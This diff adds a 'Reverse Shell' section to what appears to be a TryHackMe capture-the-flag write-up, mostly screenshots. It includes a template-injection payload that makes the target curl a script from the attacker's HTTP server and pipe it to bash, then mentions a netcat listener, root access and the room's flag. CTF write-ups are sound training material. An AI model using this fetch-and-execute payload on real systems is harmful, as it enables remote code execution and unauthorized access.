@@ -276,6 +276,31 @@ But I still want to use reverse shell so lets try again!
 
 # 9) Reverse Shell
 
+###### 1) Get the script
+<img width="1139" height="587" alt="image" src="https://github.com/user-attachments/assets/37a8fda5-7059-4238-aa86-3ba83d321c89" />
+<img width="685" height="206" alt="image" src="https://github.com/user-attachments/assets/45b9fea2-8ca2-4322-b744-464c8dd97183" />
+
+
+###### 2) open http server on own machine
+<img width="822" height="73" alt="image" src="https://github.com/user-attachments/assets/f92cccde-d684-49ce-969f-c9732a64a58f" />
+
+
+###### 3) make the box send a request for the script we wrote 
+paylod: ```{{['curl http://<your ip>:8000/script.sh | bash','']|sort('passthru')}}```
+<img width="837" height="383" alt="image" src="https://github.com/user-attachments/assets/a07a6d2d-f438-4c9e-98b4-6b04a9c8dd65" />
+
+Run the netcat:
+<img width="788" height="349" alt="image" src="https://github.com/user-attachments/assets/060e0cbd-1aff-4cdb-8fbc-0dedeb9bcab8" />
+
+
+rcv the packet:
+<img width="788" height="349" alt="image" src="https://github.com/user-attachments/assets/6bb6cc29-e278-4fdc-adbc-f3896e7e2943" />
+
+And then we get root access:
+<img width="838" height="733" alt="image" src="https://github.com/user-attachments/assets/a88de1b1-1e78-40ff-a5ef-cef42f9835c0" />
+
+ls for the flag and...:
+and then we get the flag: ```THM{5735172b6c147f4dd649872f73e0fdea}```
 
 
 
